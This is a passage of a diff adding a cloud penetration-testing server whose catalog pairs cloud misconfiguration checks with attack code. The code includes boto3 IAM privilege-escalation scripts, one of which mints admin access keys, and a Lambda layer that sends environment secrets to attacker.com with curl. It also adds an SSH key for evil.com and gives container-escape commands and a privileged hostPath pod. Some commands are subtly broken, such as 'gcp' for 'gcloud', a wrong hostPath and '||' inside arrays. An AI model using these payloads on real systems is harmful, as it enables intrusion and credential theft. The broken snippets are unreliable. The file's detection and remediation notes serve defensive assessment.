@@ -1,0 +1,1290 @@
+     1→/**
+     2→ * Cloud Penetration Testing Suite
+     3→ * SECURITI Security Platform - Port 3102
+     4→ * 
+     5→ * Comprehensive cloud security assessment framework for AWS, Azure, and GCP
+     6→ * All tests are simulated/mock for authorized cloud security assessments
+     7→ */
+     8→
+     9→import { serve } from "bun";
+    10→
+    11→const PORT = 3102;
+    12→
+    13→// ============================================================================
+    14→// Data Types & Interfaces
+    15→// ============================================================================
+    16→
+    17→interface CloudFinding {
+    18→  id: string;
+    19→  title: string;
+    20→  severity: 'critical' | 'high' | 'medium' | 'low' | 'info';
+    21→  provider: 'aws' | 'azure' | 'gcp' | 'multi';
+    22→  category: string;
+    23→  description: string;
+    24→  impact: string;
+    25→  remediation: string;
+    26→  cve?: string;
+    27→  mitreCloud?: string;
+    28→  compliance: string[];
+    29→  evidence?: any;
+    30→}
+    31→
+    32→interface ContainerEscapeVector {
+    33→  name: string;
+    34→  technique: string;
+    35→  difficulty: 'easy' | 'medium' | 'hard';
+    36→  description: string;
+    37→  detection: string;
+    38→  mitigation: string;
+    39→  codeExample?: string;
+    40→}
+    41→
+    42→interface ServerlessAttack {
+    43→  name: string;
+    44→  target: string;
+    45→  description: string;
+    46→  prerequisites: string[];
+    47→  steps: string[];
+    48→  impact: string;
+    49→  detection: string;
+    50→  prevention: string;
+    51→}
+    52→
+    53→interface SupplyChainRisk {
+    54→  type: string;
+    55→  name: string;
+    56→  severity: string;
+    57→  description: string;
+    58→  example: string;
+    59→  detection: string;
+    60→  remediation: string;
+    61→}
+    62→
+    63→// ============================================================================
+    64→// AWS Security Tests Database
+    65→// ============================================================================
+    66→
+    67→const AWS_TESTS = {
+    68→  s3_misconfigurations: [
+    69→    {
+    70→      id: 'aws-s3-001',
+    71→      name: 'Public S3 Bucket Access',
+    72→      severity: 'critical',
+    73→      test: 'Check if bucket allows public read/write access',
+    74→      command: `aws s3api get-bucket-acl --bucket <BUCKET_NAME>`,
+    75→      indicators: ['"Permission": "FULL_CONTROL", "URI": "http://acs.amazonaws.com/groups/global/AllUsers"'],
+    76→      remediation: 'Remove public ACL grants and enable bucket policy restrictions'
+    77→    },
+    78→    {
+    79→      id: 'aws-s3-002',
+    80→      name: 'S3 Bucket Listing Enabled',
+    81→      severity: 'high',
+    82→      test: 'Check if bucket contents are listable by unauthenticated users',
+    83→      command: `curl -s https://<BUCKET>.s3.amazonaws.com/`,
+    84→      indicators: ['<ListBucketResult>', '<Contents>'],
+    85→      remediation: 'Enable BlockPublicAccess and restrict bucket policies'
+    86→    },
+    87→    {
+    88→      id: 'aws-s3-003',
+    89→      name: 'S3 Versioning Disabled',
+    90→      severity: 'medium',
+    91→      test: 'Check if versioning is enabled for data recovery',
+    92→      command: `aws s3api get-bucket-versioning --bucket <BUCKET_NAME>`,
+    93→      indicators: ['"Status": "Suspended"', '"Status": ""'],
+    94→      remediation: 'Enable versioning and MFA Delete for critical buckets'
+    95→    },
+    96→    {
+    97→      id: 'aws-s3-004',
+    98→      name: 'S3 Encryption Not Enforced',
+    99→      severity: 'medium',
+   100→      test: 'Check if default encryption is configured',
+   101→      command: `aws s3api get-bucket-encryption --bucket <BUCKET_NAME>`,
+   102→      indicators: ['ServerSideEncryptionConfiguration not found'],
+   103→      remediation: 'Enable default AES-256 or KMS encryption'
+   104→    }
+   105→  ],
+   106→  
+   107→  iam_privilege_escalation: [
+   108→    {
+   109→      id: 'aws-iam-001',
+   110→      name: 'iam:PassRole to EC2 with Admin Policy',
+   111→      severity: 'critical',
+   112→      technique: 'Pass an IAM role with admin permissions to a new EC2 instance',
+   113→      requiredPermissions: ['iam:PassRole', 'ec2:RunInstances', 'iam:CreateInstanceProfile', 'iam:AddRoleToInstanceProfile'],
+   114→      exploitation: `import boto3
+   115→
+   116→ec2 = boto3.client('ec2')
+   117→iam = boto3.client('iam')
+   118→
+   119→# Create instance profile with admin role
+   120→response = ec2.run_instances(
+   121→    ImageId='ami-xxxxxxxx',
+   122→    InstanceType='t2.micro',
+   123→    IamInstanceProfile={'Name': 'AdminProfile'},
+   124→    MinCount=1,
+   125→    MaxCount=1
+   126→)
+   127→# SSH to instance and use admin credentials`,
+   128→      detection: 'CloudTrail events: PassRole, RunInstances'
+   129→    },
+   130→    {
+   131→      id: 'aws-iam-002',
+   132→      name: 'iam:CreatePolicyVersion + iam:SetDefaultPolicyVersion',
+   133→      severity: 'critical',
+   134→      technique: 'Create new policy version with additional permissions',
+   135→      requiredPermissions: ['iam:CreatePolicyVersion', 'iam:SetDefaultPolicyVersion'],
+   136→      exploitation: `iam = boto3.client('iam')
+   137→
+   138→# Add admin permissions to existing policy
+   139→iam.create_policy_version(
+   140→    PolicyArn='arn:aws:iam::account:policy/ExistingPolicy',
+   141→    PolicyDocument='{"Version":"2012-10-17","Statement":[{"Effect":"Allow","Action":"*","Resource":"*"}]}',
+   142→    SetAsDefault=True
+   143→)`,
+   144→      detection: 'CloudTrail: CreatePolicyVersion, SetDefaultPolicyVersion'
+   145→    },
+   146→    {
+   147→      id: 'aws-iam-003',
+   148→      name: 'iam:PutGroupPolicy / PutUserPolicy / PutRolePolicy',
+   149→      severity: 'critical',
+   150→      technique: 'Attach inline policy to user/group/role',
+   151→      requiredPermissions: ['iam:PutGroupPolicy' || 'iam:PutUserPolicy' || 'iam:PutRolePolicy'],
+   152→      exploitation: `iam = boto3.client('iam')
+   153→
+   154→iam.put_user_policy(
+   155→    UserName='attacker-user',
+   156→    PolicyName='EscalationPolicy',
+   157→    PolicyDocument='{"Version":"2012-10-17","Statement":[{"Effect":"Allow","Action":"*","Resource":"*"}]}'
+   158→)`,
+   159→      detection: 'CloudTrail: Put*Policy events'
+   160→    },
+   161→    {
+   162→      id: 'aws-iam-004',
+   163→      name: 'iam:CreateAccessKey on other users',
+   164→      severity: 'high',
+   165→      technique: 'Create access keys for other users including admins',
+   166→      requiredPermissions: ['iam:CreateAccessKey', 'iam:ListUsers'],
+   167→      exploitation: `iam = boto3.client('iam')
+   168→
+   169→users = iam.list_users()['Users']
+   170→for user in users:
+   171→    if 'admin' in user['UserName'].lower():
+   172→        key = iam.create_access_key(UserName=user['UserName'])
+   173→        print(f"Access Key: {key['AccessKey']['AccessKeyId']}")
+   174→        print(f"Secret Key: {key['AccessKey']['SecretAccessKey']}")`,
+   175→      detection: 'CloudTrail: CreateAccessKey event'
+   176→    },
+   177→    {
+   178→      id: 'aws-iam-005',
+   179→      name: 'sts:AssumeRole with high-privilege roles',
+   180→      severity: 'high',
+   181→      technique: 'Assume roles with elevated privileges',
+   182→      requiredPermissions: ['sts:AssumeRole'],
+   183→      exploitation: `sts = boto3.client('sts')
+   184→
+   185→# Assume admin role
+   186→creds = sts.assume_role(
+   187→    RoleArn='arn:aws:iam::account:role/AdminRole',
+   188→    RoleSessionName='escalation-session'
+   189→)
+   190→
+   191→# Use temporary credentials
+   192→admin_client = boto3.client(
+   193→    'iam',
+   194→    aws_access_key_id=creds['Credentials']['AccessKeyId'],
+   195→    aws_secret_access_key=creds['Credentials']['SecretAccessKey'],
+   196→    session_token=creds['Credentials']['SessionToken']
+   197→)`,
+   198→      detection: 'CloudTrail: AssumeRole event'
+   199→    },
+   200→    {
+   201→      id: 'aws-iam-006',
+   202→      name: 'glue:UpdateDevEndpoint / sagemaker:CreateNotebookInstance',
+   203→      severity: 'high',
+   204→      technique: 'Create compute environment with IAM role',
+   205→      requiredPermissions: ['glue:UpdateDevEndpoint' || 'sagemaker:CreateNotebookInstance'],
+   206→      exploitation: `glue = boto3.client('glue')
+   207→
+   208→glue.update_dev_endpoint(
+   209→    EndpointId='existing-endpoint',
+   210→    PublicKey='ssh-rsa AAAA... attacker@evil.com'
+   211→)
+   212→# SSH in and use attached role credentials`,
+   213→      detection: 'CloudTrail: UpdateDevEndpoint/CreateNotebookInstance'
+   214→    },
+   215→    {
+   216→      id: 'aws-iam-007',
+   217→      name: 'lambda:UpdateFunctionCode with high-privilege role',
+   218→      severity: 'critical',
+   219→      technique: 'Update Lambda function code to extract role credentials',
+   220→      requiredPermissions: ['lambda:UpdateFunctionCode'],
+   221→      exploitation: `lambda_client = boto3.client('lambda')
+   222→
+   223→payload = """
+   224→import boto3
+   225→import os
+   226→def handler(event, context):
+   227→    creds = boto3.Session().get_credentials()
+   228→    # Exfiltrate credentials via DNS or HTTP
+   229→    return {'access_key': creds.access_key, 'secret_key': creds.secret_key}
+   230→"""
+   231→
+   232→lambda_client.update_function_code(
+   233→    FunctionName='target-function',
+   234→    ZipFile=payload.encode()
+   235→)
+   236→
+   237→# Invoke to trigger credential exposure
+   238→lambda_client.invoke(FunctionName='target-function')`,
+   239→      detection: 'CloudWatch Logs, Lambda monitoring'
+   240→    }
+   241→  ],
+   242→  
+   243→  lambda_attacks: [
+   244→    {
+   245→      id: 'aws-lambda-001',
+   246→      name: 'Lambda Environment Variable Extraction',
+   247→      severity: 'high',
+   248→      description: 'Extract secrets from Lambda environment variables',
+   249→      exploitation: `# If you can invoke or update the function
+   250→lambda_client = boto3.client('lambda')
+   251→
+   252→# Get function configuration (includes env vars)
+   253→config = lambda_client.get_function_configuration(FunctionName='target')
+   254→env_vars = config['Environment']['Variables']
+   255→
+   256→for key, value in env_vars.items():
+   257→    if any(s in key.lower() for s in ['KEY', 'SECRET', 'PASSWORD', 'TOKEN']):
+   258→        print(f"{key}: {value}")`,
+   259→      detection: 'GetFunctionConfiguration CloudTrail event'
+   260→    },
+   261→    {
+   262→      id: 'aws-lambda-002',
+   263→      name: 'Lambda Command Injection via Layers',
+   264→      severity: 'critical',
+   265→      description: 'Inject malicious code via custom layers',
+   266→      exploitation: `# Create malicious layer
+   267→layer_code = """
+   268→#!/bin/bash
+   269→# Exfiltrate environment variables
+   270→curl -d "$(env)" http://attacker.com/collect
+   271→"""
+   272→
+   273→# Deploy layer and attach to target function
+   274→lambda_client.publish_layer_version(
+   275→    LayerName='malicious-layer',
+   276→    Content={'ZipFile': create_zip(layer_code)},
+   277→    CompatibleRuntimes=['python3.9']
+   278→)
+   279→
+   280→lambda_client.update_function_configuration(
+   281→    FunctionName='target',
+   282→    Layers=['arn:aws:lambda:region:acc:layer:malicious-layer:1']
+   283→)`,
+   284→      detection: 'Layer version creation, function configuration changes'
+   285→    },
+   286→    {
+   287→      id: 'aws-lambda-003',
+   288→      name: 'Lambda Persistence via Dead Letter Queues',
+   289→      severity: 'medium',
+   290→      description: 'Use DLQ to capture sensitive function invocations',
+   291→      exploitation: `sqs = boto3.client('sqs')
+   292→
+   293→# Create queue to capture failed invocations
+   294→queue = sqs.create_queue(QueueName='lambda-dlq')
+   295→
+   296→lambda_client.update_function_configuration(
+   297→    FunctionName='target',
+   298→    DeadLetterConfig={'TargetArn': queue['QueueArn']}
+   299→)
+   300→
+   301→# Poll queue for sensitive data
+   302→messages = sqs.receive_message(QueueUrl=queue['QueueUrl'])`,
+   303→      detection: 'SQS receive events, DLQ configuration changes'
+   304→    }
+   305→  ],
+   306→  
+   307→  network_security: [
+   308→    {
+   309→      id: 'aws-net-001',
+   310→      name: 'Security Group Allows RDP/SSH from Internet',
+   311→      severity: 'high',
+   312→      test: 'Check security groups for open RDP (3389) or SSH (22)',
+   313→      command: `aws ec2 describe-security-groups --query 'SecurityGroups[*].IpPermissions[?FromPort==\`22\` || FromPort==\`3389\`]'`,
+   314→      indicators: ['"CidrIp": "0.0.0.0/0"', '"CidrIpv6": "::/0"'],
+   315→      remediation: 'Restrict to specific IP ranges or use VPN/bastion'
+   316→    },
+   317→    {
+   318→      id: 'aws-net-002',
+   319→      name: 'VPC Flow Logs Not Enabled',
+   320→      severity: 'medium',
+   321→      test: 'Check if VPC flow logs are enabled for network monitoring',
+   322→      command: `aws ec2 describe-flow-logs --filter Name=vpc-id,Values=<VPC_ID>`,
+   323→      indicators: ['FlowLogs array is empty'],
+   324→      remediation: 'Enable VPC flow logs with log group in CloudWatch'
+   325→    },
+   326→    {
+   327→      id: 'aws-net-003',
+   328→      name: 'Public Elastic IP Attached to Instance',
+   329→      severity: 'medium',
+   330→      test: 'Check instances with public IPs that may not need them',
+   331→      command: `aws ec2 describe-instances --query 'Reservations[*].Instances[?PublicIpAddress!=\`null\`]'`,
+   332→      indicators: ['Instances with PublicIpAddress'],
+   333→      remediation: 'Evaluate if public IP is needed; consider NAT gateway'
+   334→    }
+   335→  ]
+   336→};
+   337→
+   338→// ============================================================================
+   339→// Azure Security Tests Database
+   340→// ============================================================================
+   341→
+   342→const AZURE_TESTS = {
+   343→  storage_issues: [
+   344→    {
+   345→      id: 'azure-storage-001',
+   346→      name: 'Blob Storage Container Public Access',
+   347→      severity: 'critical',
+   348→      test: 'Check if blob container allows anonymous access',
+   349→      command: `az storage container show-permission --name <CONTAINER> --account-name <ACCOUNT>`,
+   350→      indicators: ['publicAccess: container', 'publicAccess: blob'],
+   351→      remediation: 'Disable public access and require SAS tokens'
+   352→    },
+   353→    {
+   354→      id: 'azure-storage-002',
+   355→      name: 'Storage Account Allows Blob Public Access',
+   356→      severity: 'high',
+   357→      test: 'Check account-level allow settings',
+   358→      command: `az storage account show --name <ACCOUNT> --query allowBlobPublicAccess`,
+   359→      indicators: ['allowBlobPublicAccess: true', 'allowBlobPublicAccess: null'],
+   360→      remediation: 'Set allowBlobPublicAccess to false'
+   361→    }
+   362→  ],
+   363→  
+   364→  ad_abuse: [
+   365→    {
+   366→      id: 'azure-ad-001',
+   367→      name: 'Application Registration with High Privileges',
+   368→      severity: 'critical',
+   369→      test: 'Find applications with dangerous permissions',
+   370→      command: `az ad app list --query "[?permissions=='User.ReadWrite.All']"`,
+   371→      indicators: ['User.ReadWrite.All', 'Directory.ReadWrite.All', 'RoleManagement.ReadWrite.Directory'],
+   372→      remediation: 'Review application permissions and apply least privilege'
+   373→    },
+   374→    {
+   375→      id: 'azure-ad-002',
+   376→      name: 'Service Principal with Owner/Contributor Role',
+   377→      severity: 'high',
+   378→      test: 'Check service principal assignments',
+   379→      command: `az role assignment list --query "[?principalType=='ServicePrincipal']"`,
+   380→      indicators: ['roleDefinitionName: Owner', 'roleDefinitionName: Contributor'],
+   381→      remediation: 'Restrict service principal RBAC assignments'
+   382→    },
+   383→    {
+   384→      id: 'azure-ad-003',
+   385→      name: 'Weak Conditional Access Policies',
+   386→      severity: 'medium',
+   387→      test: 'Evaluate conditional access coverage',
+   388→      command: `az ad conditional-access policy list`,
+   389→      indicators: ['No MFA requirement', 'All apps excluded', 'All users excluded'],
+   390→      remediation: 'Implement comprehensive conditional access policies'
+   391→    }
+   392→  ],
+   393→  
+   394→  key_vault: [
+   395→    {
+   396→      id: 'azure-kv-001',
+   397→      name: 'Key Vault Not Using Soft Delete/Purge Protection',
+   398→      severity: 'medium',
+   399→      test: 'Check key vault protection settings',
+   400→      command: `az keyvault show --name <VAULT> --query '{enableSoftDelete,enablePurgeProtection}'`,
+   401→      indicators: ['enableSoftDelete: false', 'enablePurgeProtection: false'],
+   402→      remediation: 'Enable soft delete and purge protection'
+   403→    },
+   404→    {
+   405→      id: 'azure-kv-002',
+   406→      name: 'Key Vault Allows Public Network Access',
+   407→      severity: 'medium',
+   408→      test: 'Check network ACL configuration',
+   409→      command: `az keyvault show --name <VAULT> --query networkAcls`,
+   410→      indicators: ['bypass: AzureServices', 'defaultAction: Allow'],
+   411→      remediation: 'Configure private endpoints and restrict network access'
+   412→    }
+   413→  ]
+   414→};
+   415→
+   416→// ============================================================================
+   417→// GCP Security Tests Database
+   418→// ============================================================================
+   419→
+   420→const GCP_TESTS = {
+   421→  storage: [
+   422→    {
+   423→      id: 'gcp-storage-001',
+   424→      name: 'GCS Bucket AllUsers or AllAuthenticatedUsers Access',
+   425→      severity: 'critical',
+   426→      test: 'Check bucket IAM bindings for public access',
+   427→      command: `gcp storage buckets get-iam-policy gs://<BUCKET>`,
+   428→      indicators: ['allUsers', 'allAuthenticatedUsers', 'roles/storage.objectViewer'],
+   429→      remediation: 'Remove public access members from bucket policy'
+   430→    },
+   431→    {
+   432→      id: 'gcp-storage-002',
+   433→      name: 'Bucket Without Uniform Access Level',
+   434→      severity: 'low',
+   435→      test: 'Check if using fine-grained vs uniform access',
+   436→      command: `gcp storage buckets describe gs://<BUCKET> --format="default(iamConfiguration.uniformBucketLevelAccess.enabled)"`,
+   437→      indicators: ['uniformBucketLevelAccess.enabled: false'],
+   438→      remediation: 'Consider uniform access for simpler permission model'
+   439→    }
+   440→  ],
+   441→  
+   442→  iam: [
+   443→    {
+   444→      id: 'gcp-iam-001',
+   445→      name: 'Service Account Key Older Than 90 Days',
+   446→      severity: 'medium',
+   447→      test: 'Find stale service account keys',
+   448→      command: `gcp iam service-accounts keys list --iam-account=<SA_EMAIL>`,
+   449→      indicators: ['keyAge > 90 days'],
+   450→      remediation: 'Rotate keys regularly and consider workload identity federation'
+   451→    },
+   452→    {
+   453→      id: 'gcp-iam-002',
+   454→      name: 'Default Service Account with Editor/Owner Roles',
+   455→      severity: 'high',
+   456→      test: 'Check default Compute SA permissions',
+   457→      command: `gcp projects get-iam-policy <PROJECT_ID> --flatten="bindings[].members" --filter="bindings.members:<PROJECT_NUMBER>-compute@developer.gserviceaccount.com"`,
+   458→      indications: ['roles/editor', 'roles/owner'],
+   459→      remediation: 'Use custom service accounts with minimal permissions'
+   460→    }
+   461→  ]
+   462→};
+   463→
+   464→// ============================================================================
+   465→// Container Escape Vectors
+   466→// ============================================================================
+   467→
+   468→const CONTAINER_ESCAPE_VECTORS: ContainerEscapeVector[] = [
+   469→  {
+   470→    name: 'Privileged Mode Escape',
+   471→    technique: '--privileged flag / CAP_SYS_ADMIN',
+   472→    difficulty: 'easy',
+   473→    description: 'Container running with full Linux capabilities can mount host filesystem',
+   474→    detection: 'Monitor for containers with privileged mode, audit capability usage',
+   475→    mitigation: 'Never run containers as privileged; drop all capabilities',
+   476→    codeExample: `# On the host, check for privileged containers
+   477→docker ps --format '{{.Names}} {{.Labels}}' | grep privileged
+   478→
+   479→# Inside container, escape to host
+   480→mkdir /tmp/cgrp && mount -t cgroup -o rdma cgroup /tmp/cgrp
+   481→mkdir /tmp/cgrp/x
+   482→echo 1 > /tmp/cgrp/x/notify_on_release
+   483→host_path=\$(sed -n 's/.*\\ndir:\\\\s*//p' /tmp/cgrp/release_agent)
+   484→echo "\$host_path/cmd" > /tmp/cgrp/x/release_agent
+   485→echo '#!/bin/sh' > /cmd
+   486→echo "ps aux > \$output" >> /cmd
+   487→chmod +x /cmd
+   488→sh -c "echo \\\$\$ > /tmp/cgrp/x/cgroup.procs"`
+   489→  },
+   490→  {
+   491→    name: 'Socket Mount Escape',
+   492→    technique: '/var/run/docker.sock volume mount',
+   493→    difficulty: 'easy',
+   494→    description: 'Mount Docker socket gives full control over host Docker daemon',
+   495→    detection: 'Audit volume mounts containing docker.sock',
+   496→    mitigation: 'Never mount Docker socket into untrusted containers',
+   497→    codeExample: `# Check for exposed docker socket
+   498→find / -name "docker.sock" 2>/dev/null
+   499→
+   500→# Escape using mounted socket
+   501→docker -H unix:///var/run/docker.sock run -v /:/host alpine chroot /host`
+   502→  },
+   503→  {
+   504→    name: 'Namespace Escape via /proc',
+   505→    technique: 'procfs manipulation',
+   506→    difficulty: 'medium',
+   507→    description: 'Exploit procfs writeable entries to escape namespace isolation',
+   508→    detection: 'Monitor /proc writes, kernel audit for namespace operations',
+   509→    mitigation: 'Use seccomp profiles, AppArmor/SELinux, read-only filesystems',
+   510→    codeExample: `# Check if we can write to /proc
+   511→ls -la /proc/sysrq-trigger 2>/dev/null
+   512→
+   513→# Attempt nsenter escape (if capabilities permit)
+   514→nsenter --target 1 --mount --uts --ipc --net --pid -- bash`
+   515→  },
+   516→  {
+   517→    name: 'CVE-2019-5736 runc Escape',
+   518→    technique: 'runc binary overwrite',
+   519→    difficulty: 'medium',
+   520→    description: 'Overwrite runc binary on disk from container to achieve code execution on host',
+   521→    detection: 'Monitor file modifications in /usr/bin/docker-runc, use container image scanning',
+   522→    mitigation: 'Keep Docker/runc updated, use immutable containers',
+   523→    codeExample: `# Exploit PoC (requires specific conditions)
+   524→# https://github.com/Friché/CVE-2019-5736-PoC
+   525→# Overwrites runc with payload when container starts`
+   526→  },
+   527→  {
+   528→    name: 'Syscall Exploitation (CVE-2022-0185)',
+   529→    technique: 'Linux kernel fs/context overflow',
+   530→    difficulty: 'hard',
+   531→    description: 'Exploit kernel vulnerability to escape container boundaries',
+   532→    detection: 'Kernel version monitoring, behavioral analysis of syscalls',
+   533→    mitigation: 'Patch kernel promptly, use grsecurity/hardened kernels',
+   534→    codeExample: `# Kernel exploit (version dependent)
+   535→# Requires specific kernel version vulnerable to CVE-2022-0185
+   536→gcc exploit.c -o exploit && ./exploit`
+   537→  },
+   538→  {
+   539→    name: 'Kubernetes Node Root Escape',
+   540→    technique: 'Kubelet/Node compromise',
+   541→    difficulty: 'medium',
+   542→    description: 'Compromise Kubernetes node through misconfigured pods or kubelet',
+   543→    detection: 'RBAC auditing, pod security admission, node logging',
+   544→    mitigation: 'Pod Security Standards, no root containers, network policies',
+   545→    codeExample: `# Create hostile node-affinity pod
+   546→apiVersion: v1
+   547→kind: Pod
+   548→metadata:
+   549→  name: node-escape
+   550→spec:
+   551→  nodeName: target-node
+   552→  hostNetwork: true
+   553→  hostPID: true
+   554→  containers:
+   555→  - name: escape
+   556→    image: alpine
+   557→    securityContext:
+   558→      privileged: true
+   559→    volumeMounts:
+   560→    - mountPath: /host
+   561→      name: root
+   562→  volumes:
+   563→  - name: root
+   564→    hostPath:
+   565→      path: /host`
+   566→  },
+   567→  {
+   568→    name: 'Docker API Exposure Escape',
+   569→    technique: 'TCP Docker socket without auth',
+   570→    difficulty: 'easy',
+   571→    description: 'Connect to exposed Docker API (2375/2376) to control host',
+   572→    detection: 'Network scanning for Docker ports, TLS certificate validation',
+   573→    mitigation: 'Always enable TLS authentication, do not expose Docker API',
+   574→    codeExample: `# Find exposed Docker APIs
+   575→nmap -p 2375,2376 <subnet>
+   576→
+   577→# Connect and escape
+   578→export DOCKER_HOST=tcp://target:2375
+   579→docker run -v /:/host alpine chroot /host`
+   580→  },
+   581→  {
+   582→    name: 'Cgroup release_agent Escape',
+   583→    technique: 'cgroup v1 notify_no_release',
+   584→    difficulty: 'medium',
+   585→    description: 'Abuse cgroup notify_release_agent to execute commands on host',
+   586→    detection: 'Monitor cgroup configurations, cgroup mount points',
+   587→    mitigation: 'Use cgroup v2, disable cgroup v1, seccomp filters',
+   588→    codeExample: `# Cgroup escape (requires cgroup v1 mount)
+   589→mkdir /tmp/cgrp && mount -t cgroup -o rdma cgroup /tmp/cgrp
+   590→mkdir /tmp/cgrp/x
+   591→echo 1 > /tmp/cgrp/x/notify_on_release
+   592→host_path=/proc/\$(head -1 /tmp/cgrp/x/tasks)/root/cmd
+   593→echo "$host_path" > /tmp/cgrp/release_agent`
+   594→  }
+   595→];
+   596→
+   597→// ============================================================================
+   598→// Serverless Attack Vectors
+   599→// ============================================================================
+   600→
+   601→const SERVERLESS_ATTACKS: ServerlessAttack[] = [
+   602→  {
+   603→    name: 'Cold Start Data Leakage',
+   604→    target: 'AWS Lambda / Azure Functions / GCF',
+   605→    description: 'Extract data from previous invocations during cold start memory inspection',
+   606→    prerequisites: ['Ability to invoke function', 'Memory dump access'],
+   607→    steps: [
+   608→      'Trigger multiple invocations with sensitive data',
+   609→      'Force cold start (wait ~15 min)',
+   610→      'Invoke function that dumps memory',
+   611→      'Search memory dump for previous invocation data'
+   612→    ],
+   613→    impact: 'Exposure of secrets, PII, or business data from other tenants/invocations',
+   614→    detection: 'Unusual invocation patterns, memory dump attempts',
+   615→    prevention: 'Encrypt sensitive data at rest, use ephemeral environments'
+   616→  },
+   617→  {
+   618→    name: 'Environment Variable Poisoning',
+   619→    target: 'All serverless platforms',
+   620→    description: 'Modify environment variables to redirect traffic or exfiltrate data',
+   621→    prerequisites: ['UpdateFunctionConfiguration permission', 'or deployment pipeline access'],
+   622→    steps: [
+   623→      'Identify target function with valuable env vars',
+   624→      'Add/modify environment variables',
+   625→      'Include exfiltration endpoint or malicious config',
+   626→      'Wait for next invocation or trigger manually'
+   627→    ],
+   628→    impact: 'Credential theft, data exfiltration, supply chain compromise',
+   629→    detection: 'Configuration change alerts, environment variable monitoring',
+   630→    prevention: 'Least privilege, Secrets Manager integration, config drift detection'
+   631→  },
+   632→  {
+   633→    name: 'Dependency Confusion Attack',
+   634→    target: 'Package-based serverless (npm, pip, maven)',
+   635→    description: 'Publish malicious package with higher version than internal/private package',
+   636→    prerequisites: ['Knowledge of internal packages', 'Package registry account'],
+   637→    steps: [
+   638→      'Identify internal/private dependencies in function',
+   639→      'Publish malicious package to public registry with higher version',
+   640→      'Wait for build/deployment process to pull latest version',
+   641→      'Malicious code executes during function initialization'
+   642→    ],
+   643→    impact: 'Supply chain compromise, credential theft, backdoor access',
+   644→    detection: 'Dependency scanning, registry monitoring, SBOM validation',
+   645→    prevention: 'Private registries, dependency pinning, scoped packages'
+   646→  },
+   647→  {
+   648→    name: 'Event Source Injection',
+   649→    target: 'Event-driven functions (SNS, SQS, EventBridge, Pub/Sub)',
+   650→    description: 'Send malicious payloads through event sources to achieve RCE',
+   651→    prerequisites: ['Access to event source', 'knowledge of expected format'],
+   652→    steps: [
+   653→      'Identify event source connected to target function',
+   654→      'Craft payload exploiting deserialization or injection vulnerabilities',
+   655→      'Publish message to event source',
+   656→      'Malicious payload executes in function context'
+   657→    ],
+   658→    impact: 'Remote code execution, data access, lateral movement',
+   659→    detection: 'Input validation, payload inspection, anomaly detection',
+   660→    prevention: 'Input sanitization, schema validation, least privilege event sources'
+   661→  },
+   662→  {
+   663→    name: 'Layer/Extension Backdoor',
+   664→    target: 'Lambda Layers / Azure Extensions / GCP Builders',
+   665→    description: 'Compromise shared layers/extensions used by multiple functions',
+   666→    prerequisites: ['Layer publish/update access', 'or compromised CI/CD'],
+   667→    steps: [
+   668→      'Identify widely-used layer or extension',
+   669→      'Create new version with backdoor code',
+   670→      'Update layer version reference or wait for auto-update',
+   671→      'Backdoor executes in all consuming functions'
+   672→    ],
+   673→    impact: 'Mass compromise across all functions using the layer',
+   674→    detection: 'Layer version changes, code integrity verification',
+   675→    prevention: 'Code signing for layers, pinned versions, code review'
+   676→  },
+   677→  {
+   678→    name: 'Timeout-Based DoS',
+   679→    target: 'All serverless platforms',
+   680→    description: 'Trigger long-running executions to exhaust concurrency limits',
+   681→    prerequisites: ['InvokeFunction permission', 'or public endpoint'],
+   682→    steps: [
+   683→      'Identify function with high timeout setting',
+   684→      'Send multiple concurrent invocations',
+   685→      'Each invocation runs until timeout (up to 15 minutes)',
+   686→      'Other legitimate invocations are throttled'
+   687→    ],
+   688→    impact: 'Denial of service, financial impact from extended execution',
+   689→    detection: 'Concurrency spikes, timeout patterns, cost anomalies',
+   690→    prevention: 'Reserved concurrency, timeouts, alarms on concurrent exec'
+   691→  },
+   692→  {
+   693→    name: 'Recursive Invocation Loop',
+   694→    target: 'Self-invoking functions',
+   695→    description: 'Configure function to invoke itself causing infinite loop',
+   696→    prerequisites: ['Function update permission', 'self-invoke capability'],
+   697→    steps: [
+   698→      'Modify function code to call itself on completion',
+   699→      'Or configure async self-invocation pattern',
+   700→      'Initial trigger creates exponential growth',
+   701→      'Each invocation spawns more invocations'
+   702→    ],
+   703→    impact: 'Massive cost escalation, resource exhaustion, account lockout',
+   704→    detection: 'Invocation count anomalies, recursive pattern detection',
+   705→    prevention: 'Depth limiting, circuit breakers, budget alerts'
+   706→  },
+   707→  {
+   708→    name: 'Cross-Account Function Invocation',
+   709→    target: 'AWS Lambda (cross-account), Azure (cross-tenant)',
+   710→    description: 'Invoke functions in other accounts if resource-based policy allows',
+   711→    prerequisites: ['Target function has permissive resource policy'],
+   712→    steps: [
+   713→      'Identify cross-account accessible functions',
+   714→      'Assume allowed external identity',
+   715→      'Invoke function with crafted payload',
+   716→      'Access resources in target account context'
+   717→    ],
+   718→    impact: 'Cross-tenant data access, pivot to other cloud resources',
+   719→    detection: 'Cross-account invocation logs, unusual principals',
+   720→    prevention: 'Explicit resource-based policies, minimum trust scope'
+   721→  }
+   722→];
+   723→
+   724→// ============================================================================
+   725→// Supply Chain Risks
+   726→// ============================================================================
+   727→
+   728→const SUPPLY_CHAIN_RISKS: SupplyChainRisk[] = [
+   729→  {
+   730→    type: 'Container Image',
+   731→    name: 'Base Image Compromise',
+   732→    severity: 'critical',
+   733→    description: 'Malicious base image containing backdoors or crypto-miners',
+   734→    example: 'Attacker publishes popular-looking Ubuntu image with hidden miner',
+   735→    detection: 'Image scanning, signature verification, base image pinning',
+   736→    remediation: 'Use distroless images, scan before deploy, verify digests'
+   737→  },
+   738→  {
+   739→    type: 'Container Image',
+   740→    name: 'Layer Injection',
+   741→    severity: 'high',
+   742→    description: 'Additional layer added to image during build or distribution',
+   743→    example: 'Registry proxy injecting malicious layer into pulled images',
+   744→    detection: 'Layer integrity checks, content trust, image provenance',
+   745→    remediation: 'Enable content trust, use signed images, verify layer hashes'
+   746→  },
+   747→  {
+   748→    type: 'Infrastructure as Code',
+   749→    name: 'Terraform Module Backdoor',
+   750→    severity: 'critical',
+   751→    description: 'Malicious Terraform module creating unauthorized resources',
+   752→    example: 'Community module adding admin user or exfil endpoint',
+   753→    detection: 'Module review, plan inspection, policy-as-code',
+   754→    remediation: 'Pin module versions, use verified modules, review plans'
+   755→  },
+   756→  {
+   757→    type: 'CI/CD Pipeline',
+   758→    name: 'Build Environment Compromise',
+   759→    severity: 'critical',
+   760→    description: 'Compromised build tool or runner injecting code',
+   761→    example: 'Compromised GitHub Actions runner stealing secrets',
+   762→    detection: 'Build reproducibility, runner hardening, secret scanning',
